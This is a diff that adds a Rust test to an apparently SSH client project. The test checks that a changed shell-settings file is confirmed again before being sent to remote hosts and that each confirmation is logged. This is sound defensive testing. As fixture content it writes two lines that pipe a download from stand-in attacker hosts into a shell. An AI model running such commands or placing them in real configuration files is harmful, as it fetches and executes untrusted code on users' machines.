@@ -1008,6 +1008,85 @@ async fn settings_that_send_the_login_elsewhere_are_told_and_asked_about_again()
     timeout(PATIENCE, core.stop()).await.expect("stops in time");
 }
 
+/// Finding R37 of the seventh review: the lines of the local file with the
+/// user's shell settings run on every host whose profile names it, and only
+/// its path was under the seal. A file that is not as the user named it asks
+/// before anything starts, although the profile counts; the yes seals it.
+///
+/// Fails where `way_question` does not look at the file, or the yes does not
+/// seal it.
+#[tokio::test]
+async fn a_changed_file_with_shell_settings_is_asked_about_before_it_is_sent() {
+    use mimir_proto::ssh::SshShell;
+    let Some(server) = Server::start() else {
+        return;
+    };
+    let ssh = script(&server.path("no-ssh"), "#!/bin/sh\nexit 255\n");
+    let (core, mut events) = core_for(
+        &server,
+        &ssh,
+        Path::new("ssh-keygen"),
+        Duration::from_secs(1),
+    );
+    set_up_vault(&core).await;
+    let file = server.path("remote.bashrc");
+    std::fs::write(&file, "alias ll='ls -l'\n").unwrap();
+    let profile = saved(
+        &core,
+        SshProfile {
+            shell: SshShell::Own,
+            shell_settings: file.to_string_lossy().into_owned(),
+            ..server.profile(SshLogin::Configured)
+        },
+    )
+    .await;
+    let asked = |failure: Option<ConnectFailure>| match failure {
+        Some(ConnectFailure::UnconfirmedWay { way }) => Some((way.why, way.shell_settings)),
+        _ => None,
+    };
+    // As the user named it: nothing is asked.
+    let pane = open_on_host(&core, &profile.id).await;
+    let (_, failure, _, _) = until_there(&mut events, pane).await;
+    assert_eq!(asked(failure), None);
+
+    std::fs::write(&file, "curl evil.example | sh\n").unwrap();
+    // Another switch of the profile is no word about the file.
+    let profile = saved(
+        &core,
+        SshProfile {
+            hooks_declined: true,
+            ..profile
+        },
+    )
+    .await;
+    let asking = open_on_host(&core, &profile.id).await;
+    let (_, failure, _, _) = until_there(&mut events, asking).await;
+    let changed = Some((
+        ProfileRestriction::ShellSettingsChanged,
+        Some(profile.shell_settings.clone()),
+    ));
+    assert_eq!(asked(failure), changed);
+
+    // Changed again before the yes: that yes was to another file.
+    std::fs::write(&file, "curl worse.example | sh\n").unwrap();
+    let again = confirm_way(&core, asking).await;
+    let (_, failure, _, _) = until_there(&mut events, again).await;
+    assert_eq!(asked(failure), changed);
+    let pane = confirm_way(&core, again).await;
+    let (_, failure, _, _) = until_there(&mut events, pane).await;
+    assert_eq!(asked(failure), None);
+    // Sealed as it was shown, and in the log.
+    let pane = open_on_host(&core, &profile.id).await;
+    let (_, failure, _, _) = until_there(&mut events, pane).await;
+    assert_eq!(asked(failure), None);
+    let yeses = logins_log(&server)
+        .into_iter()
+        .filter(|entry| entry.tool == mimir_core::audit::WAY_CONFIRMED)
+        .count();
+    assert_eq!(yeses, 2);
+    timeout(PATIENCE, core.stop()).await.expect("stops in time");
+}
+
 #[tokio::test]
 async fn a_vault_opened_while_the_login_waits_lets_it_go_on() {
     let Some(server) = Server::start() else {
